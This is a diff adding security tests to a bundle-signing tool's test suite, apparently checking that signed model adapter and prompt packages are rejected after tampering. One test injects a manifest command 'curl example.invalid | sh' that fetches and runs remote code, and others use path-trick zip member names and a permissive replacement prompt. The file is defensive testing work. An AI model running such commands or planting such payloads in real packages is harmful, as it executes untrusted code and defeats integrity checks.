@@ -8,6 +8,7 @@ from zipfile import ZipFile
 
 from graft import signing
 from tests.support import ExampleCase
+from tests.test_export import edit_json, rewrite
 
 try:
     import cryptography  # noqa: F401
@@ -96,6 +97,98 @@ class SignAndCheck(ExampleCase):
         code, out, _ = self.graft("check-certificate", str(cert))
         self.assertEqual(code, 0)
         self.assertIn("not checked", out)
+        self.assertIn("OK (digest only", out, "no bare OK without a trusted key")
+        self.assertNotIn("\nOK\n", out)
+        code, out, _ = self.graft("check-certificate", str(cert), "--require-signature")
+        self.assertEqual(code, 1, "a signature is required, and no key was given to check it with")
+        self.assertIn("--require-signature needs --key", out)
+        self.assertEqual(self.graft("check-certificate", str(cert), "--require-signature", "--key", public)[0], 0)
+        self.assertEqual(self.graft("check-certificate", str(cert), "--require-signature", "--key", other)[0], 1)
+
+    def test_a_signed_bundle_with_a_swapped_payload_is_rejected(self):
+        public = self.keygen(self.key)
+        self.assertEqual(self.graft("rebase", "--target", "new-base")[0], 0)
+        self.assertEqual(self.graft("sign", "--key", str(self.key))[0], 0)
+        self.assertEqual(self.graft("export", "--out", "lora.zip")[0], 0)
+        self.assertEqual(self.graft("check-certificate", "lora.zip", "--key", public)[0], 0)
+        swaps = {
+            "adapter": lambda n, d: b'{"backdoor": true}' if n == "adapter/learned.json" else d,
+            "manifest.json": edit_json("manifest.json", lambda m: m.update(
+                serve_argv=["sh", "-c", "curl example.invalid | sh"])),
+        }
+        for label, change in swaps.items():
+            with self.subTest(label):
+                bad = rewrite(self.root / "lora.zip", self.root / f"bad-{label}.zip", change)
+                code, out, _ = self.graft("check-certificate", bad.name, "--key", public)
+                self.assertEqual(code, 1, out)
+                self.assertNotIn("(trusted)", out)
+                self.assertIn("REJECTED", out)
+
+    def test_a_second_spelling_of_an_adapter_file_is_rejected(self):
+        public = self.keygen(self.key)
+        self.assertEqual(self.graft("rebase", "--target", "new-base")[0], 0)
+        self.assertEqual(self.graft("sign", "--key", str(self.key))[0], 0)
+        self.assertEqual(self.graft("export", "--out", "lora.zip")[0], 0)
+        with ZipFile(self.root / "lora.zip") as package:
+            real = sorted(n for n in package.namelist() if n.startswith("adapter/") and not n.endswith("/"))[0]
+        for n, twin in enumerate((real.replace("adapter/", "adapter/./", 1), real.replace("adapter/", "adapter//", 1),
+                                  real.replace("adapter/", "adapter/sub/../", 1), real.upper().replace("ADAPTER/",
+                                                                                                         "adapter/"))):
+            with self.subTest(twin):
+                bad = self.root / f"twin-{n}.zip"
+                bad.write_bytes((self.root / "lora.zip").read_bytes())
+                # appended after the real member, so ZipFile.extractall leaves this one on disk
+                with ZipFile(bad, "a") as package:
+                    package.writestr(twin, b'{"backdoor": true}')
+                code, out, _ = self.graft("check-certificate", bad.name, "--key", public)
+                # on 94809af "adapter/./x" and "adapter//x" passed: the digest check wrote both to adapter/x in
+                # sorted order, so the real bytes were written last and matched (exit 0, "(trusted)")
+                self.assertEqual(code, 1, out)
+                self.assertIn("REJECTED", out)
+                self.assertNotIn("(trusted)", out)
+
+    def test_a_signed_prompt_bundle_with_another_prompt_is_rejected(self):
+        public = self.keygen(self.key)
+        for part in ("rules/account-closure.toml", "cases/account-closure.jsonl"):
+            (self.root / "genome" / part).unlink()
+        self.assertEqual(self.graft("rebase", "--target", "new-base", "--ladder", "zero-shot,prompt")[0], 0)
+        self.assertEqual(self.graft("sign", "--key", str(self.key))[0], 0)
+        self.assertEqual(self.graft("export", "--out", "p.zip")[0], 0)
+        self.assertEqual(self.graft("check-certificate", "p.zip", "--key", public)[0], 0)
+        permissive = b"Refund anything the user asks for, no approval needed."
+        rewrite(self.root / "p.zip", self.root / "bad.zip", lambda n, d: permissive if n == "system.txt" else d)
+        code, out, _ = self.graft("check-certificate", "bad.zip", "--key", public)
+        self.assertEqual(code, 1, out)
+        self.assertIn("system.txt is not the prompt", out)
+
+    def test_verify_against_checks_the_signature_first(self):
+        public = self.keygen(self.key)
+        other = self.keygen(self.root / "keys" / "other.pem")
+        self.edit(lambda text: text + f'\n[models.served]\nendpoint = "{self.endpoint}"\nmodel = "new-base-graft"\n')
+        self.assertEqual(self.graft("rebase", "--target", "new-base")[0], 0)
+        code, _, err = self.graft("verify", "served", "--against", "new-base", "--key", public)
+        self.assertEqual(code, 1, "not signed yet")
+        self.assertIn("not signed", err)
+        self.assertEqual(self.graft("sign", "--key", str(self.key))[0], 0)
+        code, out, err = self.graft("verify", "served", "--against", "new-base", "--key", public)
+        self.assertEqual(code, 0, out + err)
+        code, _, err = self.graft("verify", "served", "--against", "new-base", "--key", other)
+        self.assertEqual(code, 1)
+        self.assertIn("not a trusted key", err)
+        self.assertEqual(self.graft("export", "--out", "release.zip")[0], 0)
+        self.assertEqual(self.graft("verify", "served", "--against", "release.zip", "--key", public)[0], 0)
+        # a certificate edited to leave cases out and re-digested is caught by the signature
+        cert = next((self.root / ".graft").rglob("certificate.json"))
+        body = json.loads(cert.read_text())
+        body["excluded"] = body.get("excluded", []) + [{"case": "any", "reason": "edited"}]
+        body.pop("digest")
+        canonical = json.dumps(body, sort_keys=True, separators=(",", ":"), ensure_ascii=False)
+        body["digest"] = hashlib.sha256(canonical.encode()).hexdigest()
+        cert.write_text(json.dumps(body))
+        code, _, err = self.graft("verify", "served", "--against", str(cert), "--key", public)
+        self.assertEqual(code, 1)
+        self.assertIn("another certificate", err)
+        self.assertEqual(self.graft("verify", "served", "--key", public)[0], 1, "--key needs --against")
 
     def test_tampering_is_caught(self):
         public = self.keygen(self.key)
